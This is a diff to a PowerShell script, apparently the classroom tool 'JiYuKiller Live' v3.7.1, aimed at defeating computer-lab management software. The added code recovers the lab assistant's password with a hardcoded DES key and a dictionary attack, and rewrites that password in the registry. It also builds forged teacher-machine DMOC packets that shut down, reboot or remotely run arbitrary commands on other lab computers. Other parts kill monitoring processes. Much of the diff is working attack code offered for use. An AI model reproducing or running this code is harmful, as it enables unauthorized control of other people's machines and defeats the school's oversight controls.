@@ -3,16 +3,16 @@
     JiYuKiller Live —— 无 exe、无需重启、S 模式下即可运行的机房工具箱（纯 PowerShell 版）
 
 .DESCRIPTION
-    学校机器开了 S 模式（Pro in S mode）+ 重启还原时，第三方 exe 一律被内核拦下（CI/WDAC 策略），
-    装不上、跑不了、改完策略重启又被还原卡吃掉。
+    学校机器开启 S 模式时，Windows 可能通过 WDAC/ConstrainedLanguage 同时限制 exe 与脚本能力。
+    本脚本是纯 PowerShell 即时版，不做内核绕过：FullLanguage 下才能使用 WinForms、网络类型与指令；
+    受限语言模式仅保留 cmdlet 级 env/defense/pwd，并明确返回代码 3。
 
-    本脚本只依赖 Windows 自带组件（powershell.exe + .NET Framework + csc.exe），
-    全程内存运行、不落地任何 PE 文件，因此在 S 模式会话里可以立刻使用：
+    FullLanguage 下提供以下能力：
 
       1) 本机防御：杀极域/机房助手/传奇/联想进程、清自启动、全屏广播窗口化（含热键守护）
       2) 密码：机房小助手临时密码（5 个版本区间）、反解、极域卸载密码/Knock 口令
       3) 扫描：ARP 表 + 并发 ICMP，秒出在线机器并标教师机
-      4) 极域指令：关机/重启/弹消息/远程运行/黑屏/恢复（DMC 协议包，字段与主程序逐字节一致）
+      4) 极域指令：关机/重启/弹消息/远程运行（DMC 协议包，字段与主程序逐字节一致）；黑屏/恢复仅保留实验库接口，未经真机确认，不提供 GUI 按钮
       5) 环境体检：S 模式状态、还原卡迹象、管理员权限、能否绕过限制的可行性
 
 .PARAMETER Action
@@ -26,7 +26,7 @@
     JiYuKiller-Live.bat -Action defense -DryRun
 
 .NOTES
-    作者：Rb9-1376    版本：3.3.0
+    作者：Rb9-1376    版本：3.7.1（与主程序同步；纯 PowerShell 能力范围见文章）
     仅用于你拥有管理权限的机房运维与教学测试环境。
 #>
 [CmdletBinding()]
@@ -48,11 +48,12 @@ param(
     [switch]$GuiProbe,
     [int]$Threads = 64,
     [int]$Timeout = 800,
-    [int]$Countdown = 0
+    [int]$Countdown = 0,
+    [string]$Wordlist = ''
 )
 
 $ErrorActionPreference = 'Continue'
-$script:Version = '3.3.0'
+$script:Version = '3.7.1'
 $script:LogFile = $null
 $script:PInvoke = $false
 $script:Win32 = $null
@@ -356,13 +357,20 @@ function Get-TargetProcesses {
     $result = @()
     foreach ($p in (Get-Process -ErrorAction SilentlyContinue)) {
         $ln = $p.ProcessName.ToLower()
-        if ($map.ContainsKey($ln)) {
-            $path = ''
-            try { $path = $p.Path } catch { }
+        $path = ''
+        try { $path = $p.Path } catch { }
+        $kind = $null
+        if ($map.ContainsKey($ln)) { $kind = $map[$ln] }
+        elseif ($ln -eq 'about') {
+            $title = ''
+            try { $title = $p.MainWindowTitle } catch { }
+            if (Test-JykAssistantIdentity -Name $ln -Path $path -Title $title) { $kind = '机房助手' }
+        }
+        if ($kind) {
             $result += [pscustomobject]@{
                 Name    = $p.ProcessName
                 Id      = $p.Id
-                Kind    = $map[$ln]
+                Kind    = $kind
                 Path    = $path
                 Started = (try { $p.StartTime.ToString('HH:mm:ss') } catch { '-' })
             }
@@ -679,7 +687,7 @@ $end
 }
 
 function Invoke-DefenseAll {
-    Write-Section '本机防御（S 模式可用）'
+    Write-Section '本机防御（纯 PowerShell）'
     $targets = Get-TargetProcesses
     if ($targets.Count -eq 0) { Write-Out '未发现极域/机房助手/传奇/联想进程' }
     else { $targets | Format-Table Name, Id, Kind, Started -AutoSize | Out-String | Write-Host }
@@ -712,6 +720,188 @@ function Get-MachineAscii {
     param([string]$Computer = $env:COMPUTERNAME)
     if ([string]::IsNullOrEmpty($Computer)) { return 65 }
     return [int][char]$Computer.Substring($Computer.Length - 1, 1)
+}
+
+# ══════════════════════════════════════════════════════════════════
+#  v3.7.1：真机 10.2+ 用户密码（与主程序同一算法和注册表边界）
+#  权威校验值 HKLM(64)\SOFTWARE\zz；HKCU\Software\n 只是可能陈旧的候选缓存。
+# ══════════════════════════════════════════════════════════════════
+function Get-JykAssistantCommonCandidates {
+    return @(
+        'admin123', '114514', '123456', '12345678', '123456789', '1234567890', '111111', '000000',
+        '888888', '666666', '123123', '123321', '5201314', 'abc123', 'abc123456', 'a123456', '123456a',
+        'password', 'Password1', 'admin', 'admin888', 'Admin123', 'Admin@123', 'admin@123', 'admin123456',
+        'qwerty', 'qwerty123', 'qwer1234', '123qwe', '1qaz2wsx', 'jfglzs', 'jfglzs123', 'jiyu123'
+    )
+}
+
+function Test-JykAssistantIdentity {
+    param([string]$Name, [string]$Path = '', [string]$Title = '')
+    $known = @('机房管理助手', '机房小助手', '课堂小助手', 'jfglzs', 'Assistant', 'JFAssistant', '机房助手')
+    if ($known -contains $Name) { return $true }
+    if ($Name -ne 'about') { return $false }
+    # S 模式下不把任意 about.exe 当成助手；只认可信的 GUI 标题或官方三件套同目录证据。
+    if ($Title -and $Title -match '(机房|课堂).{0,12}助手') { return $true }
+    if (-not $Path) { return $false }
+    try {
+        $dir = [System.IO.Path]::GetDirectoryName($Path)
+        return ([System.IO.File]::Exists([System.IO.Path]::Combine($dir, 'set.exe')) -and
+                [System.IO.File]::Exists([System.IO.Path]::Combine($dir, 'jfglzs.exe')))
+    } catch { return $false }
+}
+
+function ConvertTo-JykAssistantCipher {
+    param([AllowEmptyString()][string]$Plain)
+    $des = [System.Security.Cryptography.DES]::Create()
+    try {
+        $des.Mode = [System.Security.Cryptography.CipherMode]::CBC
+        $des.Padding = [System.Security.Cryptography.PaddingMode]::PKCS7
+        $des.Key = [System.Text.Encoding]::ASCII.GetBytes('zm2025jf')
+        $des.IV = [System.Text.Encoding]::ASCII.GetBytes('m2025jfg')
+        $raw = [System.Text.Encoding]::UTF8.GetBytes($Plain)
+        $tr = $des.CreateEncryptor()
+        try { $out = $tr.TransformFinalBlock($raw, 0, $raw.Length) } finally { $tr.Dispose() }
+        return [Convert]::ToBase64String($out)
+    } finally { $des.Dispose() }
+}
+
+function ConvertFrom-JykAssistantCipher {
+    param([AllowEmptyString()][string]$Cipher)
+    if ($Cipher -notmatch '^[A-Za-z0-9+/]+={0,2}$' -or ($Cipher.Length % 4) -ne 0) { return $null }
+    $des = [System.Security.Cryptography.DES]::Create()
+    try {
+        $des.Mode = [System.Security.Cryptography.CipherMode]::CBC
+        $des.Padding = [System.Security.Cryptography.PaddingMode]::PKCS7
+        $des.Key = [System.Text.Encoding]::ASCII.GetBytes('zm2025jf')
+        $des.IV = [System.Text.Encoding]::ASCII.GetBytes('m2025jfg')
+        $raw = [Convert]::FromBase64String($Cipher)
+        if ([Convert]::ToBase64String($raw) -cne $Cipher) { return $null }
+        $tr = $des.CreateDecryptor()
+        try { $plain = $tr.TransformFinalBlock($raw, 0, $raw.Length) } finally { $tr.Dispose() }
+        $strict = New-Object System.Text.UTF8Encoding($false, $true)
+        $text = $strict.GetString($plain)
+        if ((Test-JykAssistantPasswordText $text)) { return $null }
+        return $text
+    } catch { return $null } finally { $des.Dispose() }
+}
+
+function Test-JykAssistantPasswordText {
+    param([AllowEmptyString()][string]$Plain)
+    if ($null -eq $Plain -or $Plain.Length -lt 6 -or $Plain.Length -gt 127) { return '长度须为 6..127' }
+    foreach ($ch in $Plain.ToCharArray()) { if ([int]$ch -lt 32 -or [int]$ch -gt 126) { return '仅允许 ASCII 32..126' } }
+    return ''
+}
+
+function Get-JykAssistantDigest {
+    param([Parameter(Mandatory)][string]$Plain)
+    if ((Test-JykAssistantPasswordText $Plain)) { throw '口令不满足 6..127 个可打印 ASCII 字符' }
+    $cipher = ConvertTo-JykAssistantCipher $Plain
+    $md5 = [System.Security.Cryptography.MD5]::Create()
+    try { $h = $md5.ComputeHash([System.Text.Encoding]::ASCII.GetBytes($cipher)) } finally { $md5.Dispose() }
+    $hex = -join ($h | ForEach-Object { $_.ToString('x2') })
+    return $hex.Substring(10, 20)
+}
+
+function Test-JykAssistantDigest {
+    param([string]$Plain, [string]$Authority)
+    if ($Authority -notmatch '^[0-9a-f]{20}$') { return $false }
+    if (Test-JykAssistantPasswordText $Plain) { return $false }
+    try { return ((Get-JykAssistantDigest $Plain) -ceq $Authority) } catch { return $false }
+}
+
+function Get-JykRegValue {
+    param([Microsoft.Win32.RegistryHive]$Hive, [Microsoft.Win32.RegistryView]$View, [string]$SubKey, [string]$Name)
+    $base = $null; $key = $null
+    try {
+        $base = [Microsoft.Win32.RegistryKey]::OpenBaseKey($Hive, $View)
+        $key = $base.OpenSubKey($SubKey, $false)
+        if ($null -eq $key) { return $null }
+        return [string]$key.GetValue($Name, '', [Microsoft.Win32.RegistryValueOptions]::DoNotExpandEnvironmentNames)
+    } catch { return $null } finally { if ($key) { $key.Dispose() }; if ($base) { $base.Dispose() } }
+}
+
+function Get-JykAssistantPassword {
+    <# 解出 n 仅是候选；必须与权威 zz 匹配。支持内置弱口令与可选 UTF-8 行字典，绝不写注册表。 #>
+    param([string]$DictionaryPath = '')
+    $authority = Get-JykRegValue ([Microsoft.Win32.RegistryHive]::LocalMachine) ([Microsoft.Win32.RegistryView]::Registry64) 'SOFTWARE' 'zz'
+    if ($authority -notmatch '^[0-9a-f]{20}$') {
+        return [pscustomobject]@{ Success = $false; Password = ''; Authority = [string]$authority; Tested = 0; Candidate = ''; Message = "权威 HKLM(64)\\SOFTWARE\\zz 缺失或格式不符：[$authority]" }
+    }
+    $cacheCipher = Get-JykRegValue ([Microsoft.Win32.RegistryHive]::CurrentUser) ([Microsoft.Win32.RegistryView]::Registry64) 'Software' 'n'
+    $candidate = $null; $tested = 0
+    if ($cacheCipher) {
+        $candidate = ConvertFrom-JykAssistantCipher $cacheCipher
+        if ($null -ne $candidate) {
+            $tested++
+            if (Test-JykAssistantDigest $candidate $authority) {
+                return [pscustomobject]@{ Success = $true; Password = $candidate; Authority = $authority; Tested = $tested; Candidate = $candidate; Message = 'n 解出的候选与权威 zz 校验一致' }
+            }
+        }
+    }
+    foreach ($p in (Get-JykAssistantCommonCandidates)) {
+        $tested++
+        if (Test-JykAssistantDigest $p $authority) {
+            return [pscustomobject]@{ Success = $true; Password = $p; Authority = $authority; Tested = $tested; Candidate = $(if ($candidate) { $candidate } else { '' }); Message = '内置字典与权威 zz 校验命中' }
+        }
+    }
+    if ($DictionaryPath) {
+        if (-not [System.IO.File]::Exists($DictionaryPath)) {
+            return [pscustomobject]@{ Success = $false; Password = ''; Authority = $authority; Tested = $tested; Candidate = [string]$candidate; Message = ('缓存候选未获确认，字典不存在：' + $DictionaryPath) }
+        }
+        foreach ($p in [System.IO.File]::ReadAllLines($DictionaryPath, [System.Text.Encoding]::UTF8)) {
+            if (Test-JykAssistantPasswordText $p) { continue }
+            $tested++
+            if (Test-JykAssistantDigest $p $authority) {
+                return [pscustomobject]@{ Success = $true; Password = $p; Authority = $authority; Tested = $tested; Candidate = $(if ($candidate) { $candidate } else { '' }); Message = '外部字典与权威 zz 校验命中' }
+            }
+        }
+    }
+    $note = if ($candidate) { "n 解出候选 [$candidate]，但与 zz 不符（缓存可能陈旧）" } else { 'n 缺失、不可逆或不是真机 10.2 信封' }
+    return [pscustomobject]@{ Success = $false; Password = ''; Authority = $authority; Tested = $tested; Candidate = [string]$candidate; Message = ("{0}；已核验 {1} 个候选未命中（不证明不存在其他口令）" -f $note, $tested) }
+}
+
+function Set-JykAssistantPassword {
+    <# 写 HKLM64\SOFTWARE\zz 与两视图 HKCU\Software\n；先完整读取旧快照，再写；回读不符或异常时恢复并复核旧值。 #>
+    param([Parameter(Mandatory)][string]$Password, [switch]$DryRun)
+    $err = Test-JykAssistantPasswordText $Password
+    if ($err) { throw ('口令不合法：' + $err) }
+    $cipher = ConvertTo-JykAssistantCipher $Password
+    $digest = Get-JykAssistantDigest $Password
+    if ($DryRun) { return [pscustomobject]@{ Success = $true; DryRun = $true; Verified = $false; Password = $Password; Cipher = $cipher; Digest = $digest; Views = 0; Message = 'DryRun：仅计算，未写注册表' } }
+    $zzBase = $null; $snapZz = $false; $snapN = $false; $wroteZz = $false; $wroteN = $false
+    $saved = @{ zzExists = $false; zz = $null; n64Exists = $false; n64 = $null; n32Exists = $false; n32 = $null }
+    try {
+        $hk = [Microsoft.Win32.RegistryKey]::OpenBaseKey('LocalMachine','Registry64')
+        try { $zzBase = $hk.OpenSubKey('SOFTWARE',$true); if ($null -eq $zzBase) { throw '无法以写权限打开 HKLM(64)\SOFTWARE' } } finally { if ($hk) { $hk.Dispose() } }
+        $saved.zzExists = (@($zzBase.GetValueNames()) -contains 'zz')
+        if ($saved.zzExists) { $saved.zz = $zzBase.GetValue('zz',$null,[Microsoft.Win32.RegistryValueOptions]::DoNotExpandEnvironmentNames) }
+        $snapZz = $true
+        foreach ($vn in @('64','32')) {
+            $cu = [Microsoft.Win32.RegistryKey]::OpenBaseKey('CurrentUser', ('Registry' + $vn))
+            try { $sk = $cu.OpenSubKey('Software',$true); if ($null -eq $sk) { throw ('无法以写权限打开 HKCU(' + $vn + ')\Software') }; try { $saved['n'+$vn+'Exists'] = (@($sk.GetValueNames()) -contains 'n'); if ($saved['n'+$vn+'Exists']) { $saved['n'+$vn] = $sk.GetValue('n',$null,[Microsoft.Win32.RegistryValueOptions]::DoNotExpandEnvironmentNames) } } finally { if ($sk) { $sk.Dispose() } } } finally { if ($cu) { $cu.Dispose() } }
+        }
+        $snapN = $true
+        $zzBase.SetValue('zz',$digest,[Microsoft.Win32.RegistryValueKind]::String); $wroteZz = $true
+        $views = 0
+        foreach ($vn in @('64','32')) {
+            $cu = [Microsoft.Win32.RegistryKey]::OpenBaseKey('CurrentUser', ('Registry' + $vn))
+            try { $sk = $cu.OpenSubKey('Software',$true); try { $wroteN = $true; $sk.SetValue('n',$cipher,[Microsoft.Win32.RegistryValueKind]::String); if ([string]$sk.GetValue('n','',[Microsoft.Win32.RegistryValueOptions]::DoNotExpandEnvironmentNames) -ceq $cipher) { $views++ } } finally { if ($sk) { $sk.Dispose() } } } finally { if ($cu) { $cu.Dispose() } }
+        }
+        $back = [string]$zzBase.GetValue('zz','',[Microsoft.Win32.RegistryValueOptions]::DoNotExpandEnvironmentNames)
+        if (($back -ceq $digest) -and ($views -eq 2)) { return [pscustomobject]@{ Success = $true; DryRun = $false; Verified = $true; RolledBack = $false; Password = $Password; Cipher = $cipher; Digest = $digest; Views = $views; Message = '已写 zz 与两视图 n 并回读一致；请重新打开真实 about.exe，在退出框输入新口令验收' } }
+        throw '回读不一致'
+    } catch {
+        $writeError = $_.Exception.Message; $restored = $true
+        if ($wroteZz -and $snapZz) {
+            try { if ($saved.zzExists) { $zzBase.SetValue('zz',$saved.zz,[Microsoft.Win32.RegistryValueKind]::String) } else { $zzBase.DeleteValue('zz',$false) }; $now = $zzBase.GetValueNames(); $nowExists = (@($now) -contains 'zz'); if ($nowExists -ne $saved.zzExists) { $restored = $false }; if ($saved.zzExists -and ([string]$zzBase.GetValue('zz','',[Microsoft.Win32.RegistryValueOptions]::DoNotExpandEnvironmentNames) -cne [string]$saved.zz)) { $restored = $false } } catch { $restored = $false }
+        }
+        if ($wroteN -and $snapN) {
+            foreach ($vn in @('64','32')) {
+                try { $cu = [Microsoft.Win32.RegistryKey]::OpenBaseKey('CurrentUser', ('Registry' + $vn)); try { $sk = $cu.OpenSubKey('Software',$true); if ($null -eq $sk) { $restored = $false } else { try { if ($saved['n'+$vn+'Exists']) { $sk.SetValue('n',$saved['n'+$vn],[Microsoft.Win32.RegistryValueKind]::String) } else { $sk.DeleteValue('n',$false) }; $existsNow = (@($sk.GetValueNames()) -contains 'n'); if ($existsNow -ne $saved['n'+$vn+'Exists'] -or ($existsNow -and ([string]$sk.GetValue('n','',[Microsoft.Win32.RegistryValueOptions]::DoNotExpandEnvironmentNames) -cne [string]$saved['n'+$vn]))) { $restored = $false } } finally { if ($sk) { $sk.Dispose() } } } } finally { if ($cu) { $cu.Dispose() } } } catch { $restored = $false }
+            }
+        }
+        return [pscustomobject]@{ Success = $false; DryRun = $false; Verified = $false; RolledBack = ($restored -and ($wroteZz -or $wroteN)); Password = $Password; Cipher = $cipher; Digest = $digest; Views = 0; Message = ('写入失败：' + $writeError + '；旧值恢复=' + $restored) }
+    } finally { if ($zzBase) { $zzBase.Dispose() } }
 }
 
 function Get-JfglzsSet {
@@ -804,7 +994,13 @@ function Show-Pwd {
     $hits = Read-JiYuPwd
     if ($hits.Count -eq 0) { Write-Out '注册表里没有极域口令（本机可能没装极域）' }
     else { $hits | Format-Table Key, Name, Kind, Password -AutoSize | Out-String | Write-Host }
-    return [pscustomobject]@{ Jfglzs = (Get-JfglzsSet -Day $Date -AsciiChar $a); JiYu = $hits }
+
+    Write-Section '机房管理助手 v10.2+ 真实用户密码（zz 权威校验）'
+    $asst = Get-JykAssistantPassword -DictionaryPath $Wordlist
+    if ($asst.Success) { Write-Out ("已恢复真实用户密码：{0}；zz={1}，核验 {2} 个候选" -f $asst.Password, $asst.Authority, $asst.Tested) ok }
+    else { Write-Out ("未确认：{0}" -f $asst.Message) warn }
+    Write-Out '修改/重置请用 GUI 或 Set-JykAssistantPassword；写入后必须在真实 about.exe 退出框实测。'
+    return [pscustomobject]@{ Jfglzs = (Get-JfglzsSet -Day $Date -AsciiChar $a); JiYu = $hits; Assistant = $asst }
 }
 
 # ══════════════════════════════════════════════════════════════════
@@ -944,7 +1140,10 @@ function Set-U32([byte[]]$Buf, [int]$Off, [int64]$Value) {
 }
 
 function New-DmocPacket {
-    param([uint32]$CmdId, [string]$TeacherIp, [string]$Text = '', [uint32]$Countdown = 0, [switch]$Force, [uint32]$ShowMode = 0)
+    param([uint32]$CmdId, [string]$TeacherIp, [string]$Text = '', [string]$Arguments = '', [uint32]$Countdown = 0, [switch]$Force, [uint32]$ShowMode = 0)
+    # 与 Core/Protocol/JiYuPacket.cs 及已抓包验证的 V6 模板一致：
+    # @8 的 bodyLen 只是头后面的正文字节数，线上总长必须再加 28B DMOC 头。
+    # 消息 926+28=954，远程运行 878+28=906，电源/关闭应用 554+28=582。
     $bodyLen = 0x22A
     if ($CmdId -eq 0x05) { $bodyLen = 0x39E }
     if ($CmdId -eq 0x0F) { $bodyLen = 0x36E }
@@ -954,33 +1153,38 @@ function New-DmocPacket {
     Set-U32 $head 8 $bodyLen
     (New-Guid16).CopyTo($head, 12)
 
-    $body = New-Object byte[] ($bodyLen - 28)
+    $body = New-Object byte[] $bodyLen
     Set-U32 $body 0 20000
     (Get-IpBytes $TeacherIp).CopyTo($body, 4)
-
     $port = 541
-    if ($CmdId -eq 0x05) { $port = 913 }
+    $category = 0x200
+    if ($CmdId -eq 0x05) { $port = 913; $category = 0x800 }
     if ($CmdId -eq 0x0F) { $port = 865 }
     Set-U32 $body 8 $port
     Set-U32 $body 12 $port
-    Set-U32 $body 16 0x200
-    if ($CmdId -eq 0x05) { Set-U32 $body 16 0x800 }
+    Set-U32 $body 16 $category
+    Set-U32 $body 20 0
 
     if ($CmdId -eq 0x0F) {
+        # 正文偏移 + 28B 头 = 线上 @60 命令路径（512B）、@572 参数（320B）、@892/@896 两个哨兵。
+        # 真实 V6 学生端要求尾两 DWORD 都为 1；不是把整条命令行塞进命令路径字段。
         Set-U32 $body 24 0x0F
         Set-U32 $body 28 1
-        (Utf16-Pad $Text 572).CopyTo($body, 32)
-        Set-U32 $body 836 $ShowMode
+        (Utf16-Pad $Text 512).CopyTo($body, 32)
+        (Utf16-Pad $Arguments 320).CopyTo($body, 544)
+        if ($ShowMode -eq 0) { Set-U32 $body 864 1 } else { Set-U32 $body 864 $ShowMode }
+        Set-U32 $body 868 1
     } elseif ($CmdId -eq 0x05) {
         Set-U32 $body 24 0x05
-        (Utf16-Pad $Text ($body.Length - 28)).CopyTo($body, 28)
+        (Utf16-Pad $Text ($bodyLen - 28)).CopyTo($body, 28)
     } else {
         $cid = $CmdId
         if ($Force) { $cid = $cid -bor 0x10000000 }
         Set-U32 $body 24 $cid
         Set-U32 $body 28 $Countdown
         Set-U32 $body 32 1
-        if ($Text) { (Utf16-Pad $Text ($body.Length - 40)).CopyTo($body, 40) }
+        Set-U32 $body 36 0
+        if ($Text) { (Utf16-Pad $Text ($bodyLen - 40)).CopyTo($body, 40) }
     }
 
     $pkt = New-Object byte[] ($head.Length + $body.Length)
@@ -1058,7 +1262,20 @@ function Invoke-JiYuCmd {
         'reboot' { $pkt = New-DmocPacket -CmdId 0x13 -TeacherIp $Teacher -Countdown $CountdownSec -Force }
         'close' { $pkt = New-DmocPacket -CmdId 0x02 -TeacherIp $Teacher -Force }
         'message' { $pkt = New-DmocPacket -CmdId 0x05 -TeacherIp $Teacher -Text $Text }
-        'run' { $pkt = New-DmocPacket -CmdId 0x0F -TeacherIp $Teacher -Text $Text }
+        'run' {
+            # 方括号说明：-Text 是一整条命令；程序路径与参数必须分别写入协议的两个字段。
+            $line = if ($null -eq $Text) { '' } else { $Text.Trim() }
+            $cmd = $line
+            $runArgs = ''
+            if ($line.StartsWith('"')) {
+                $m = [regex]::Match($line, '^"([^"]+)"\s*(.*)$')
+                if ($m.Success) { $cmd = $m.Groups[1].Value; $runArgs = $m.Groups[2].Value }
+            } else {
+                $m = [regex]::Match($line, '^(.+?\.exe)(?:\s+(.*))?$', [System.Text.RegularExpressions.RegexOptions]::IgnoreCase)
+                if ($m.Success) { $cmd = $m.Groups[1].Value; $runArgs = $m.Groups[2].Value }
+            }
+            $pkt = New-DmocPacket -CmdId 0x0F -TeacherIp $Teacher -Text $cmd -Arguments $runArgs
+        }
         'black' { $pkt = New-BlackScreenPacket -TeacherIp $Teacher }
         'restore' { $pkt = New-BlackScreenPacket -TeacherIp $Teacher -Restore }
     }
@@ -1096,7 +1313,7 @@ function Show-LiveGui {
 
     $script:UiLog = $null
     $form = New-Object System.Windows.Forms.Form
-    $form.Text = 'JiYuKiller Live —— 无 exe · 免重启 · S 模式可用（作者 Rb9-1376）'
+    $form.Text = ('JiYuKiller Live v{0} —— 纯 PowerShell 即时版（作者 Rb9-1376）' -f $script:Version)
     $form.Size = New-Object System.Drawing.Size(1080, 720)
     $form.StartPosition = 'CenterScreen'
     $form.MinimumSize = New-Object System.Drawing.Size(900, 600)
@@ -1213,7 +1430,7 @@ function Show-LiveGui {
     $p3.Text = '③ 密码'
     $flow3 = New-Object System.Windows.Forms.FlowLayoutPanel
     $flow3.Dock = 'Top'
-    $flow3.Height = 90
+    $flow3.Height = 190
     $lblDate = New-Object System.Windows.Forms.Label
     $lblDate.Text = '日期：'
     $lblDate.AutoSize = $true
@@ -1255,7 +1472,46 @@ function Show-LiveGui {
         else { foreach ($h in $hits) { [void]$sb.AppendLine(('{0}  [{1}]  {2} = {3}' -f $h.Kind, $h.Name, $h.Key, $h.Password)) } }
         $txtPwd.Text = $sb.ToString()
     }
-    foreach ($c in @($lblDate, $dt, $lblA, $tbA, $btnCalc, $btnJY)) { $flow3.Controls.Add($c) }
+    # v3.7.1：主程序本轮真实 10.2+ 密码能力在 S 模式内同名算法同步（纯 PowerShell，不调用 exe）。
+    $lblAsPwd = New-Object System.Windows.Forms.Label
+    $lblAsPwd.Text = '真实用户密码（zz 核验）：'
+    $lblAsPwd.AutoSize = $true
+    $lblAsPwd.Padding = New-Object System.Windows.Forms.Padding(10, 9, 0, 0)
+    $tbAsPwd = New-Object System.Windows.Forms.TextBox
+    $tbAsPwd.Width = 190
+    $tbAsPwd.ReadOnly = $true
+    $showAs = {
+        param($r)
+        if ($r.Success) { $tbAsPwd.Text = $r.Password } elseif ($r.Candidate) { $tbAsPwd.Text = '未确认（缓存候选 ' + $r.Candidate + '）' } else { $tbAsPwd.Text = '未确认' }
+        $txtPwd.Text = ("机房管理助手 v10.2+ 真实用户密码`r`n" + ('-' * 60) + "`r`n" + $r.Message + "`r`n权威 zz：" + $r.Authority + "`r`n已核验：" + $r.Tested + " 个`r`n`r`n仅 zz 一致的候选才是真实口令；未命中不能证明无其他口令。`r`n写入回读不等于真机验收，须重新打开 about.exe 在退出框实测。")
+    }
+    $btnAsRead = New-Btn '读取/字典核验真实密码' { & $showAs (Get-JykAssistantPassword -DictionaryPath $tbAsDict.Text) }
+    $lblAsDict = New-Object System.Windows.Forms.Label
+    $lblAsDict.Text = '字典文件（可选 UTF-8）：'
+    $lblAsDict.AutoSize = $true
+    $lblAsDict.Padding = New-Object System.Windows.Forms.Padding(10, 9, 0, 0)
+    $tbAsDict = New-Object System.Windows.Forms.TextBox
+    $tbAsDict.Width = 230
+    $btnAsPick = New-Btn '选择字典' {
+        $dlg = New-Object System.Windows.Forms.OpenFileDialog
+        $dlg.Filter = 'UTF-8 字典 (*.txt)|*.txt|所有文件 (*.*)|*.*'
+        if ($dlg.ShowDialog() -eq [System.Windows.Forms.DialogResult]::OK) { $tbAsDict.Text = $dlg.FileName }
+    }
+    $lblAsNew = New-Object System.Windows.Forms.Label
+    $lblAsNew.Text = '新口令：'
+    $lblAsNew.AutoSize = $true
+    $lblAsNew.Padding = New-Object System.Windows.Forms.Padding(10, 9, 0, 0)
+    $tbAsNew = New-Object System.Windows.Forms.TextBox
+    $tbAsNew.Width = 190
+    $tbAsNew.Text = '114514'
+    $btnAsSet = New-Btn '修改为自定义口令并写入 zz+n' {
+        try { $r = Set-JykAssistantPassword -Password $tbAsNew.Text; & $showAs $r }
+        catch { [System.Windows.Forms.MessageBox]::Show($_.Exception.Message, '口令不合法') }
+    }
+    $btnAsReset = New-Btn '重置为 114514 并写入 zz+n' {
+        $r = Set-JykAssistantPassword -Password '114514'; & $showAs $r
+    }
+    foreach ($c in @($lblDate, $dt, $lblA, $tbA, $btnCalc, $btnJY, $lblAsPwd, $tbAsPwd, $btnAsRead, $lblAsDict, $tbAsDict, $btnAsPick, $lblAsNew, $tbAsNew, $btnAsSet, $btnAsReset)) { $flow3.Controls.Add($c) }
     $p3.Controls.Add($txtPwd)
     $p3.Controls.Add($flow3)
 
@@ -1342,9 +1598,8 @@ function Show-LiveGui {
     $bClose = & $mk 'close' '关闭应用'
     $bMsg = & $mk 'message' '弹消息'
     $bRun = & $mk 'run' '远程运行'
-    $bBlk = & $mk 'black' '黑屏'
-    $bRes = & $mk 'restore' '恢复屏幕'
-    foreach ($c in @($lblT, $tbT, $lblTg, $tbTg, $lblMsg, $tbMsg, $bShut, $bReb, $bClose, $bMsg, $bRun, $bBlk, $bRes)) { $flow5.Controls.Add($c) }
+    # 黑屏/恢复帧尚未在真实学生端观察到可逆效果，不从 GUI 提供；仅保留库函数供实验性研究。
+    foreach ($c in @($lblT, $tbT, $lblTg, $tbTg, $lblMsg, $tbMsg, $bShut, $bReb, $bClose, $bMsg, $bRun)) { $flow5.Controls.Add($c) }
     $p5.Controls.Add($txtLog)
     $p5.Controls.Add($flow5)
 
@@ -1382,7 +1637,7 @@ function Get-LanguageModeName {
 function Invoke-Main {
     param([string]$Act = $Action)
     Setup-Log
-    Write-Section ("JiYuKiller Live v{0} —— 无 exe · 免重启 · S 模式可用" -f $script:Version)
+    Write-Section ("JiYuKiller Live v{0} —— 纯 PowerShell 即时版（需 FullLanguage）" -f $script:Version)
     Write-Host ("  日志：" + $(if ($script:LogFile) { $script:LogFile } else { '(不可写)' })) -ForegroundColor DarkGray
 
     # S 模式下 PowerShell 常被 WDAC 压到 ConstrainedLanguage：GUI / Socket 都用不了。
